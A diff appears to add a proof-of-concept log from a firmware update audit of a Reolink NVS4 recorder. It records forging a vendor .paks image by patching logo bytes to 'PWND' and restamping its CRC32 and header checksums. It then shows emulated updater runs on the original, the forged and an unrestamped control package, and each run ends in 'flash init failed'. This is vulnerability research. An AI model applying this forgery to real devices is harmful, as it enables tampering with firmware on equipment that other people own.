@@ -1,0 +1,42 @@
+patched logo+0x26: 45786966 -> 50574e44 ; restamped crc 0x1b44c3c2 -> 0x30177647
+restamped SKAP head_crc -> 0xb2d72581, DIDB crc -> 0x05baa307
+wrote /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Reolink/NVS4__B08-13/_work/poc/forged.paks 36940604
+tampered.paks written (logo Exif->PWND, CRC NOT restamped)
+=== [1] original vendor pak
+$ update 0 NVS4.473_26021144.paks all 0 0
+open: No such file or directory
+open: No such file or directory
+sh: 1: reboot: not found
+[0;32m[update.cpp:43]:[0m--------------------system call failed----------------------
+[0;32m[update.cpp:43]:[0m------------------------------------------------------------
+[0;32m[flash_device.h:48]:[0mflash type:nor flash, dev_name /dev/mtd1
+[0;32m[flash_device.h:96]:[0m--------------------system call failed----------------------
+[0;32m[flash_device.h:96]:[0m------------------------------------------------------------
+[0;31m[update.cpp:243]:[0mflash init failed
+[exit status: 0]
+
+=== [2] forged pak (patched payload, CRC32 restamped)
+$ update 0 forged.paks all 0 0
+open: No such file or directory
+open: No such file or directory
+sh: 1: reboot: not found
+[0;32m[update.cpp:43]:[0m--------------------system call failed----------------------
+[0;32m[update.cpp:43]:[0m------------------------------------------------------------
+[0;32m[flash_device.h:48]:[0mflash type:nor flash, dev_name /dev/mtd1
+[0;32m[flash_device.h:96]:[0m--------------------system call failed----------------------
+[0;32m[flash_device.h:96]:[0m------------------------------------------------------------
+[0;31m[update.cpp:243]:[0mflash init failed
+[exit status: 0]
+
+=== [3] tampered pak, CRC32 NOT restamped (negative control)
+$ update 0 tampered.paks all 0 0
+open: No such file or directory
+open: No such file or directory
+sh: 1: reboot: not found
+[0;32m[update.cpp:43]:[0m--------------------system call failed----------------------
+[0;32m[update.cpp:43]:[0m------------------------------------------------------------
+[0;32m[flash_device.h:48]:[0mflash type:nor flash, dev_name /dev/mtd1
+[0;32m[flash_device.h:96]:[0m--------------------system call failed----------------------
+[0;32m[flash_device.h:96]:[0m------------------------------------------------------------
+[0;31m[update.cpp:243]:[0mflash init failed
+[exit status: 0]
